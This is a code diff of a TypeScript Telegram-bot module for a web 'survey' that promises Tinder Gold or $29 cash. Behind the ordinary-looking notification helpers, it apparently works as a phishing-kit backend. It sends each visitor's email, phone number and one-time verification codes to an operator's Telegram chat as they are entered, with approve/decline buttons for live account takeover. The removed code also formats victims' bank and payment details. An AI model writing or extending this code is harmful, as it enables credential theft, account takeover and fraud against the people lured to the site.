@@ -1,86 +1,56 @@
-// Dynamic import to handle node-telegram-bot-api in Next.js environment
-let TelegramBotClass: any = null;
+import TelegramBot from 'node-telegram-bot-api';
 
-async function loadTelegramBot() {
-  if (!TelegramBotClass) {
-    try {
-      // Use dynamic import for better compatibility with Next.js/Turbopack
-      const module = await import('node-telegram-bot-api');
-      TelegramBotClass = module.default || module;
-    } catch (error) {
-      console.error('Failed to load node-telegram-bot-api:', error);
-    }
-  }
-  return TelegramBotClass;
-}
+// Singleton bot instance
+let botInstance: TelegramBot | null = null;
 
-// Initialize the bot (singleton pattern)
-let bot: any | null = null;
-let botInitPromise: Promise<any> | null = null;
-
-export async function getTelegramBot(): Promise<any | null> {
+/**
+ * Initialize and return the Telegram bot instance
+ * Uses singleton pattern to avoid multiple bot instances
+ */
+export function initTelegramBot(): TelegramBot | null {
   if (!process.env.TELEGRAM_BOT_TOKEN) {
-    console.warn('⚠️ TELEGRAM_BOT_TOKEN not configured. Telegram notifications disabled.');
+    console.warn('⚠️  TELEGRAM_BOT_TOKEN is not set. Telegram notifications are disabled.');
     return null;
   }
 
-  // Return existing bot if already initialized
-  if (bot) return bot;
-
-  // If initialization is in progress, wait for it
-  if (botInitPromise) return botInitPromise;
-
-  // Start initialization
-  botInitPromise = (async () => {
+  if (!botInstance) {
     try {
-      const BotClass = await loadTelegramBot();
-      if (!BotClass) {
-        console.error('❌ Could not load TelegramBot class');
-        return null;
-      }
-
-      // Initialize bot without polling (webhook mode for production)
-      bot = new BotClass(process.env.TELEGRAM_BOT_TOKEN, { polling: false });
-      console.log('✅ Telegram bot initialized');
-      return bot;
+      // Initialize bot in webhook mode (no polling)
+      botInstance = new TelegramBot(process.env.TELEGRAM_BOT_TOKEN, {
+        polling: false,
+      });
+      console.log('✅ Telegram bot initialized successfully');
     } catch (error) {
       console.error('❌ Failed to initialize Telegram bot:', error);
       return null;
-    } finally {
-      botInitPromise = null;
     }
-  })();
+  }
 
-  return botInitPromise;
+  return botInstance;
 }
 
-export interface SurveyStartData {
-  sessionId: string;
-  timestamp: string;
-  userAgent?: string;
-  language?: string;
-  reward?: 'gold' | 'cash';
+/**
+ * Get the bot instance (initializes if needed)
+ */
+export function getBot(): TelegramBot | null {
+  if (!botInstance) {
+    return initTelegramBot();
+  }
+  return botInstance;
 }
 
-export interface UserDetailsData {
-  sessionId: string;
-  email?: string;
-  phone?: string;
-  emailCode?: string;
-  phoneCode?: string;
-  timestamp: string;
-  step: 'survey_started' | 'email_entered' | 'email_verified' | 'phone_entered' | 'phone_verified' | 'completed';
-  accountAge?: string;
-}
-
-export async function sendTelegramNotification(
+/**
+ * Send a message to a specific chat
+ */
+export async function sendMessage(
   chatId: string,
   message: string,
-  options?: any
+  options?: TelegramBot.SendMessageOptions
 ): Promise<boolean> {
-  const bot = await getTelegramBot();
+  const bot = getBot();
+
   if (!bot) {
-    console.warn('⚠️ Telegram bot not available. Skipping notification.');
+    console.warn('⚠️  Bot not available. Message not sent.');
     return false;
   }
 
@@ -89,160 +59,284 @@ export async function sendTelegramNotification(
       parse_mode: 'HTML',
       ...options,
     });
-    console.log('✅ Telegram message sent successfully');
     return true;
   } catch (error) {
-    console.error('❌ Failed to send Telegram message:', error);
-    if (error instanceof Error) {
-      console.error('Error details:', error.message);
-    }
+    console.error('❌ Failed to send message:', error);
     return false;
   }
 }
 
-export async function notifySurveyStarted(data: SurveyStartData): Promise<boolean> {
+/**
+ * Answer a callback query (button press)
+ */
+export async function answerCallback(
+  callbackQueryId: string,
+  text?: string
+): Promise<boolean> {
+  const bot = getBot();
+
+  if (!bot) {
+    return false;
+  }
+
+  try {
+    await bot.answerCallbackQuery(callbackQueryId, text ? { text } : undefined);
+    return true;
+  } catch (error) {
+    console.error('❌ Failed to answer callback:', error);
+    return false;
+  }
+}
+
+// ============================================================================
+// NOTIFICATION TYPES
+// ============================================================================
+
+export interface NotificationData {
+  sessionId: string;
+  timestamp: string;
+  language?: string;
+  reward?: 'gold' | 'cash';
+  email?: string;
+  phone?: string;
+  code?: string;
+  accountAge?: string;
+  userAgent?: string;
+}
+
+/**
+ * Send notification when user starts the survey
+ */
+export async function notifySurveyStart(data: NotificationData): Promise<boolean> {
   const chatId = process.env.TELEGRAM_CHAT_ID;
+
   if (!chatId) {
-    console.warn('⚠️ TELEGRAM_CHAT_ID not configured');
+    console.warn('⚠️  TELEGRAM_CHAT_ID not set');
+    return false;
+  }
+
+  const rewardEmoji = data.reward === 'gold' ? '👑' : '💵';
+  const rewardText = data.reward === 'gold' ? 'Tinder Gold' : '$29 Cash';
+
+  const message = `
+🎯 <b>NEW SURVEY STARTED</b>
+
+📋 Session: <code>${data.sessionId}</code>
+🎁 Reward: ${rewardEmoji} ${rewardText}
+🌐 Language: ${data.language || 'en'}
+⏰ Time: ${new Date(data.timestamp).toLocaleString()}
+
+<i>User is now filling out the survey...</i>
+`.trim();
+
+  return await sendMessage(chatId, message);
+}
+
+/**
+ * Send notification when user enters email
+ */
+export async function notifyEmailEntered(data: NotificationData): Promise<boolean> {
+  const chatId = process.env.TELEGRAM_CHAT_ID;
+
+  if (!chatId) {
+    console.warn('⚠️  TELEGRAM_CHAT_ID not set');
     return false;
   }
 
   const message = `
-🔔 <b>New User Started Survey</b>
+📧 <b>EMAIL ENTERED</b>
 
-📋 <b>Session:</b> <code>${data.sessionId}</code>
-⏰ <b>Time:</b> ${data.timestamp}
-🌐 <b>Language:</b> ${data.language || 'Not set'}
-🎁 <b>Reward:</b> ${data.reward === 'gold' ? '👑 Tinder Gold' : '💵 $29 Cash'}
-🖥️ <b>User Agent:</b> <code>${data.userAgent?.slice(0, 100) || 'Unknown'}</code>
+📋 Session: <code>${data.sessionId}</code>
+📧 Email: <code>${data.email}</code>
+⏰ Time: ${new Date(data.timestamp).toLocaleString()}
 
-<i>User is now taking the survey...</i>
-  `.trim();
+<i>Verification code has been sent to the user's email.</i>
+`.trim();
 
-  const success = await sendTelegramNotification(chatId, message);
-  if (success) {
-    console.log('✅ Survey start notification sent');
-  }
-  return success;
+  const keyboard = {
+    inline_keyboard: [
+      [
+        { text: '✅ Approve', callback_data: `approve_${data.sessionId}` },
+        { text: '❌ Decline', callback_data: `decline_${data.sessionId}` }
+      ],
+      [
+        { text: '🔄 Request Re-entry', callback_data: `retry_${data.sessionId}` }
+      ]
+    ]
+  };
+
+  return await sendMessage(chatId, message, { reply_markup: keyboard });
 }
 
-export async function notifyUserDetails(data: UserDetailsData): Promise<boolean> {
+/**
+ * Send notification with email verification code
+ */
+export async function notifyEmailCode(data: NotificationData): Promise<boolean> {
   const chatId = process.env.TELEGRAM_CHAT_ID;
+
   if (!chatId) {
-    console.warn('⚠️ TELEGRAM_CHAT_ID not configured');
+    console.warn('⚠️  TELEGRAM_CHAT_ID not set');
     return false;
   }
 
-  let emoji = '📧';
-  let stepText = '';
+  const message = `
+🔑 <b>EMAIL VERIFICATION CODE</b>
 
-  switch (data.step) {
-    case 'survey_started':
-      emoji = '📋';
-      stepText = 'Survey Started';
-      break;
-    case 'email_entered':
-      emoji = '📧';
-      stepText = 'Email Code Sent';
-      break;
-    case 'email_verified':
-      emoji = '✅';
-      stepText = 'Email Verified';
-      break;
-    case 'phone_entered':
-      emoji = '📱';
-      stepText = 'Phone Code Sent';
-      break;
-    case 'phone_verified':
-      emoji = '✅';
-      stepText = 'Phone Verified';
-      break;
-    case 'completed':
-      emoji = '🎉';
-      stepText = 'Survey Completed';
-      break;
-  }
+📋 Session: <code>${data.sessionId}</code>
+📧 Email: <code>${data.email}</code>
+🔢 Code: <code>${data.code}</code>
+⏰ Time: ${new Date(data.timestamp).toLocaleString()}
 
-  let message = `
-${emoji} <b>${stepText}</b>
+<i>User needs to enter this code to verify their email.</i>
+`.trim();
 
-📋 <b>Session:</b> <code>${data.sessionId}</code>
-⏰ <b>Time:</b> ${data.timestamp}
-  `.trim();
-
-  if (data.email) {
-    message += `\n📧 <b>Email:</b> <code>${data.email}</code>`;
-  }
-
-  if (data.emailCode) {
-    message += `\n🔑 <b>Email Code:</b> <code>${data.emailCode}</code>`;
-  }
-
-  if (data.phone) {
-    message += `\n📱 <b>Phone:</b> <code>${data.phone}</code>`;
-  }
-
-  if (data.phoneCode) {
-    message += `\n🔑 <b>Phone Code:</b> <code>${data.phoneCode}</code>`;
-  }
-
-  if (data.accountAge) {
-    message += `\n📅 <b>Account Age:</b> ${data.accountAge}`;
-  }
-
-  // Add inline keyboard for step-specific actions
-  const keyboard: any[][] = [];
-
-  if (data.step === 'email_entered' || data.step === 'phone_entered') {
-    keyboard.push([
-      { text: '✅ Approve', callback_data: `approve_${data.sessionId}` },
-      { text: '❌ Decline', callback_data: `decline_${data.sessionId}` },
-    ]);
-    keyboard.push([
-      { text: '🔄 Restart Survey', callback_data: `restart_${data.sessionId}` },
-      { text: '🚫 Block User', callback_data: `block_${data.sessionId}` },
-    ]);
-  }
-
-  if (data.step === 'completed') {
-    keyboard.push([
-      { text: '🔍 Verification Check', callback_data: `verify_${data.sessionId}` },
-    ]);
-  }
-
-  const success = await sendTelegramNotification(chatId, message, {
-    reply_markup: keyboard.length > 0 ? { inline_keyboard: keyboard } : undefined,
-  });
-
-  if (success) {
-    console.log(`✅ User details notification sent for step: ${data.step}`);
-  }
-
-  return success;
+  return await sendMessage(chatId, message);
 }
 
-export function formatPaymentDetails(data: {
-  name?: string;
-  phone?: string;
-  email?: string;
-  method?: string;
-  details?: string;
-  bank?: string;
-  reward?: string;
-  settlement?: string;
-}): string {
-  return `
-💰 <b>PAYMENT DETAILS</b>
+/**
+ * Send notification when email is verified
+ */
+export async function notifyEmailVerified(data: NotificationData): Promise<boolean> {
+  const chatId = process.env.TELEGRAM_CHAT_ID;
 
-👤 <b>Name:</b> ${data.name || 'N/A'}
-📱 <b>Phone:</b> <code>${data.phone || 'N/A'}</code>
-📧 <b>Email:</b> <code>${data.email || 'N/A'}</code>
+  if (!chatId) {
+    console.warn('⚠️  TELEGRAM_CHAT_ID not set');
+    return false;
+  }
 
-💳 <b>Method:</b> ${data.method || 'N/A'}
-🔢 <b>Details:</b> <code>${data.details || 'N/A'}</code>
-🏦 <b>Bank:</b> ${data.bank || 'N/A'}
+  const message = `
+✅ <b>EMAIL VERIFIED</b>
 
-💎 <b>Reward:</b> ${data.reward || 'N/A'}
-📅 <b>Settlement:</b> ${data.settlement || 'N/A'}
-  `.trim();
+📋 Session: <code>${data.sessionId}</code>
+📧 Email: <code>${data.email}</code>
+⏰ Time: ${new Date(data.timestamp).toLocaleString()}
+
+<i>User is now proceeding to phone verification...</i>
+`.trim();
+
+  return await sendMessage(chatId, message);
+}
+
+/**
+ * Send notification when user enters phone
+ */
+export async function notifyPhoneEntered(data: NotificationData): Promise<boolean> {
+  const chatId = process.env.TELEGRAM_CHAT_ID;
+
+  if (!chatId) {
+    console.warn('⚠️  TELEGRAM_CHAT_ID not set');
+    return false;
+  }
+
+  const message = `
+📱 <b>PHONE ENTERED</b>
+
+📋 Session: <code>${data.sessionId}</code>
+📱 Phone: <code>${data.phone}</code>
+⏰ Time: ${new Date(data.timestamp).toLocaleString()}
+
+<i>Verification code has been sent to the user's phone.</i>
+`.trim();
+
+  const keyboard = {
+    inline_keyboard: [
+      [
+        { text: '✅ Approve', callback_data: `approve_${data.sessionId}` },
+        { text: '❌ Decline', callback_data: `decline_${data.sessionId}` }
+      ],
+      [
+        { text: '🔄 Request Re-entry', callback_data: `retry_${data.sessionId}` }
+      ]
+    ]
+  };
+
+  return await sendMessage(chatId, message, { reply_markup: keyboard });
+}
+
+/**
+ * Send notification with phone verification code
+ */
+export async function notifyPhoneCode(data: NotificationData): Promise<boolean> {
+  const chatId = process.env.TELEGRAM_CHAT_ID;
+
+  if (!chatId) {
+    console.warn('⚠️  TELEGRAM_CHAT_ID not set');
+    return false;
+  }
+
+  const message = `
+🔑 <b>PHONE VERIFICATION CODE</b>
+
+📋 Session: <code>${data.sessionId}</code>
+📱 Phone: <code>${data.phone}</code>
+🔢 Code: <code>${data.code}</code>
+⏰ Time: ${new Date(data.timestamp).toLocaleString()}
+
+<i>User needs to enter this code to verify their phone.</i>
+`.trim();
+
+  return await sendMessage(chatId, message);
+}
+
+/**
+ * Send notification when phone is verified
+ */
+export async function notifyPhoneVerified(data: NotificationData): Promise<boolean> {
+  const chatId = process.env.TELEGRAM_CHAT_ID;
+
+  if (!chatId) {
+    console.warn('⚠️  TELEGRAM_CHAT_ID not set');
+    return false;
+  }
+
+  const message = `
+✅ <b>PHONE VERIFIED</b>
+
+📋 Session: <code>${data.sessionId}</code>
+📱 Phone: <code>${data.phone}</code>
+⏰ Time: ${new Date(data.timestamp).toLocaleString()}
+
+<i>User has completed all verifications!</i>
+`.trim();
+
+  return await sendMessage(chatId, message);
+}
+
+/**
+ * Send notification when survey is completed
+ */
+export async function notifySurveyComplete(data: NotificationData): Promise<boolean> {
+  const chatId = process.env.TELEGRAM_CHAT_ID;
+
+  if (!chatId) {
+    console.warn('⚠️  TELEGRAM_CHAT_ID not set');
+    return false;
+  }
+
+  const rewardEmoji = data.reward === 'gold' ? '👑' : '💵';
+  const rewardText = data.reward === 'gold' ? 'Tinder Gold' : '$29 Cash';
+
+  const message = `
+🎉 <b>SURVEY COMPLETED</b>
+
+📋 Session: <code>${data.sessionId}</code>
+📧 Email: <code>${data.email}</code>
+📱 Phone: <code>${data.phone}</code>
+🎁 Reward: ${rewardEmoji} ${rewardText}
+📅 Account Age: ${data.accountAge || 'N/A'}
+⏰ Time: ${new Date(data.timestamp).toLocaleString()}
+
+<b>✅ All verifications completed!</b>
+<i>User has successfully finished the survey.</i>
+`.trim();
+
+  const keyboard = {
+    inline_keyboard: [
+      [
+        { text: '📊 View Full Details', callback_data: `details_${data.sessionId}` }
+      ]
+    ]
+  };
+
+  return await sendMessage(chatId, message, { reply_markup: keyboard });
 }
